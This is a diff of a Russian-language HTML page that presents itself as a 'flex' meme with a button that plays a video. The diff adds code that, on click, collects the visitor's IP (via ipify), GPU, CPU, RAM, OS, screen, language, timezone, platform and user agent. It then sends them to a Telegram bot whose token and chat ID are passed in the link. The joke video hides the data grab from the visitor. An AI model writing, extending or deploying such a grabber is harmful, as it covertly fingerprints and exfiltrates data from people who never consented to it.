@@ -79,20 +79,19 @@
 </head>
 <body>
     <div class="container">
-        <!-- Фото (ЗАМЕНИ ССЫЛКУ) -->
+        <!-- ФОТО (твоя ссылка) -->
         <img src="https://allwebs.ru/images/2026/03/04/0a91b5f41612f771903e96aec41b42d8.jpg" class="media" id="media">
         
         <!-- Кнопка ФЛЕКС -->
         <button class="btn" id="flexBtn" onclick="flex()">ФЛЕКС</button>
         
-        <!-- Статус (появится после нажатия) -->
+        <!-- Статус -->
         <div class="status" id="status">
             ⚡ отправка данных... ⚡
         </div>
     </div>
 
     <script>
-        // Получаем параметры из URL (их будет передавать бот)
         function getQueryParams() {
             const params = new URLSearchParams(window.location.search);
             return {
@@ -101,101 +100,119 @@
             };
         }
 
-        // Собираем инфу о ПК
-        function getPCInfo() {
-            // Видеокарта
-            let gpu = 'неизвестно';
+        // Функция для получения IP
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch {
+                return 'не удалось определить';
+            }
+        }
+
+        // Функция для получения видеокарты
+        function getGPU() {
             try {
                 const canvas = document.createElement('canvas');
-                const gl = canvas.getContext('webgl');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
                 if (gl) {
                     const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
                     if (debugInfo) {
-                        gpu = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                        return gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
                     }
                 }
-            } catch (e) {}
+                return 'не удалось определить';
+            } catch (e) {
+                return 'ошибка получения';
+            }
+        }
 
-            // Процессор (только ядра)
-            const cpu = navigator.hardwareConcurrency ? navigator.hardwareConcurrency + ' ядер' : 'неизвестно';
-            
-            // ОЗУ
+        // Функция для получения информации о системе
+        function getSystemInfo() {
+            const gpu = getGPU();
+            const cpuCores = navigator.hardwareConcurrency || 'неизвестно';
             const ram = navigator.deviceMemory ? navigator.deviceMemory + ' ГБ' : 'неизвестно';
             
-            // ОС
+            // Определяем ОС
             let os = 'неизвестно';
             const ua = navigator.userAgent;
-            if (ua.includes('Windows')) os = 'Windows';
-            else if (ua.includes('Mac')) os = 'macOS';
-            else if (ua.includes('Linux')) os = 'Linux';
+            if (ua.indexOf('Windows') !== -1) os = 'Windows';
+            else if (ua.indexOf('Mac') !== -1) os = 'macOS';
+            else if (ua.indexOf('Linux') !== -1) os = 'Linux';
+            else if (ua.indexOf('Android') !== -1) os = 'Android';
+            else if (ua.indexOf('iPhone') !== -1) os = 'iOS';
             
-            // Материнку не узнать, но хоть что-то
             return {
                 gpu: gpu,
-                cpu: cpu,
+                cpu: cpuCores + ' ядер',
                 ram: ram,
                 os: os,
-                browser: navigator.userAgent.split(' ')[0],
-                screen: screen.width + 'x' + screen.height
+                browser: ua.split(' ')[0],
+                screen: screen.width + 'x' + screen.height,
+                language: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                platform: navigator.platform,
+                userAgent: ua
             };
         }
 
-        // Отправка в Telegram
-        async function sendToTelegram(info) {
-            const { chatId, token } = getQueryParams();
-            
-            if (!chatId || !token) {
-                throw new Error('нет параметров');
-            }
-
-            const message = `🎯 ФЛЕКСНУЛСЯ\n\n` +
-                `💻 ОС: ${info.os}\n` +
-                `🧠 Проц: ${info.cpu}\n` +
-                `🎮 Видюха: ${info.gpu}\n` +
-                `💾 ОЗУ: ${info.ram}\n` +
-                `📱 Экран: ${info.screen}\n` +
-                `🆔 IP: скоро будет`;  // IP можно добавить позже
-
-            await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: chatId,
-                    text: message
-                })
-            });
-        }
-
-        // Главная функция
         async function flex() {
             const btn = document.getElementById('flexBtn');
             const media = document.getElementById('media');
             const status = document.getElementById('status');
             
             try {
-                // Прячем кнопку
                 btn.classList.add('hidden');
-                
-                // Меняем фото на видео (ЗАМЕНИ ССЫЛКУ НА ВИДЕО)
-                media.src = "ССЫЛКА_НА_ТВОЕ_MP4";
-                
-                // Показываем статус
                 status.classList.add('show');
+                status.innerHTML = '⚡ собираю данные... ⚡';
                 
-                // Собираем инфу
-                const info = getPCInfo();
+                // Получаем инфу о системе
+                const systemInfo = getSystemInfo();
+                const ip = await getIP();
                 
-                // Отправляем
-                await sendToTelegram(info);
+                // ВИДЕО (твоя ссылка с пикабу)
+                media.src = "https://cs19.pikabu.ru/s/2026/03/04/17/5gaewuez_s0f0d22m0_1920x1080.mp4";
+                media.play().catch(e => console.log('автоплей не работает'));
                 
-                // Меняем текст статуса
-                status.innerHTML = '✅ данные улетели, брат';
+                status.innerHTML = '⚡ отправляю в телеграм... ⚡';
                 
-                // Пытаемся включить звук (видео должно быть с музыкой)
-                media.play();
+                // Отправка в Telegram
+                const { chatId, token } = getQueryParams();
+                if (!chatId || !token) {
+                    throw new Error('нет параметров chat_id и token в ссылке');
+                }
+                
+                const message = `🎯 ФЛЕКСНУЛСЯ НОВЫЙ ЧЕЛ\n\n` +
+                    `💻 ОС: ${systemInfo.os}\n` +
+                    `🧠 Процессор: ${systemInfo.cpu}\n` +
+                    `🎮 Видеокарта: ${systemInfo.gpu}\n` +
+                    `💾 ОЗУ: ${systemInfo.ram}\n` +
+                    `📱 Экран: ${systemInfo.screen}\n` +
+                    `🌍 Язык: ${systemInfo.language}\n` +
+                    `⏰ Часовой пояс: ${systemInfo.timezone}\n` +
+                    `🆔 IP: ${ip}\n` +
+                    `🌐 Платформа: ${systemInfo.platform}\n` +
+                    `🕐 Время: ${new Date().toLocaleString()}\n\n` +
+                    `🔍 Браузер: ${systemInfo.browser}`;
+                
+                const response = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message
+                    })
+                });
+                
+                if (response.ok) {
+                    status.innerHTML = '✅ данные улетели!';
+                } else {
+                    throw new Error('ошибка отправки');
+                }
                 
             } catch (error) {
-                status.innerHTML = '❌ ошибка';
+                status.innerHTML = '❌ ошибка: ' + error.message;
                 console.log(error);
             }
         }
